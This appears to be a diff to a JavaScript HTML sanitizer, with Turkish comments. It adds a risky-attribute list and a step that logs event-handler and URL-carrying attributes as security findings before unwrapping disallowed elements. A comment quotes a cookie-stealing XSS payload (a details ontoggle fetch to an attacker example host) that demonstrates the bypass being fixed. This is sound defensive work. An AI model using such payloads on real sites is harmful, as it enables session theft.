@@ -66,6 +66,30 @@ export const REMOVED_WITH_CONTENT = new Set([
  */
 export const DEMOTED_TAGS = new Map([['h1', 'h2']]);
 
+/**
+ * İZİN LİSTESİ DIŞI bir elementin üstünde görülünce GÜVENLİK sayılan
+ * öznitelikler (bkz. sanitizeHtml 3. adım).
+ *
+ * ⚠️ Hepsi ya olay işleyicisi ya da URL/kod taşıyıcısı: `on*`, `style`,
+ *    `<applet codebase>`, `<object data>`, `<frame src>`, `<form action>`,
+ *    `<button formaction>`, `<video poster>`, `<body background>`,
+ *    `<svg xlink:href>`. İzin verdiğimiz bir element olsaydı bunların çoğu
+ *    zaten öznitelik süzgecinden GÜVENLİK gerekçesiyle düşerdi; listede
+ *    olmayan bir elementin bunları taşıması için meşru bir sebep yok.
+ * ⚠️ `data` TAM eşleşme: `data-*` özel alanları zararsız ve çok yaygın,
+ *    onları güvenlik bulgusu saymak eski `class` hatasının aynısı olurdu.
+ */
+const RISKLI_OZNITELIKLER = new Set([
+  'style', 'src', 'srcset', 'href', 'xlink:href', 'action', 'formaction',
+  'data', 'codebase', 'archive', 'poster', 'background', 'srcdoc', 'ping',
+]);
+
+/** Bir öznitelik, izin listesi dışı elementte güvenlik bulgusu mu? */
+export function riskliOznitelik(name) {
+  const lower = String(name || '').toLowerCase();
+  return lower.startsWith('on') || RISKLI_OZNITELIKLER.has(lower);
+}
+
 /** Güvenli URL şemaları. `javascript:`, `data:`, `vbscript:` KABUL EDİLMEZ. */
 const SAFE_URL = /^(https?:\/\/|\/|#|mailto:|tel:)/i;
 
@@ -149,6 +173,27 @@ export function sanitizeHtml(input) {
     $('*').each((_, el) => {
       const tag = (el.tagName || '').toLowerCase();
       if (!tag || ALLOWED_TAGS.has(tag)) return;
+
+      /* ⚠️⚠️ ÖZNİTELİKLER ELEMENT AÇILMADAN ÖNCE TARANIYOR (08-19 düzeltmesi).
+         Eskiden bu döngü elementi doğrudan açıyordu; element gidince üstündeki
+         `on*` özniteliği de onunla birlikte yok oluyor ve 4. adımdaki
+         `security` etiketli süzgece HİÇ ULAŞMIYORDU. Geriye yalnız
+         `{type:'unwrapped', reason:'policy'}` kalıyor, `hadUnsafeContent` de
+         yalnız `security` saydığı için `false` dönüyordu. Ölçüldü:
+           <details open ontoggle="fetch('https://saldirgan.example/?c='+document.cookie)">Detay</details>
+         → passed:true, issues:[]. `<marquee onstart=…>` ve `<applet onload=…>`
+         de aynı. Zincirin devamı asıl zararı veriyordu: validationRunner
+         düzeltmeyi yalnız `!passed` iken çalıştırdığı için HAM gövde saklanıp
+         manualConnector tarafından bayt bayt dışa aktarılıyordu.
+         ⚠️ Yalnız RİSKLİ öznitelikler kaydediliyor; `<section class="x">`in
+            `class`ını da yazsaydık kullanıcıya gösterilen "şunu kaldırdık"
+            listesi gürültüye boğulur ve 08-17'de kapatılan yanlış alarm
+            sınıfı geri gelirdi. */
+      for (const attr of Object.keys(el.attribs || {})) {
+        if (!riskliOznitelik(attr)) continue;
+        removed.push({ type: 'attribute', reason: 'security', detail: `${tag}[${attr}]` });
+      }
+
       removed.push({ type: 'unwrapped', reason: 'policy', detail: tag });
       $(el).replaceWith($(el).contents());
       changed = true;
@@ -273,6 +318,7 @@ export default {
   REMOVED_WITH_CONTENT,
   DEMOTED_TAGS,
   MAX_HTML_BYTES,
+  riskliOznitelik,
   isSafeUrl,
   sanitizeHtml,
   htmlToText,
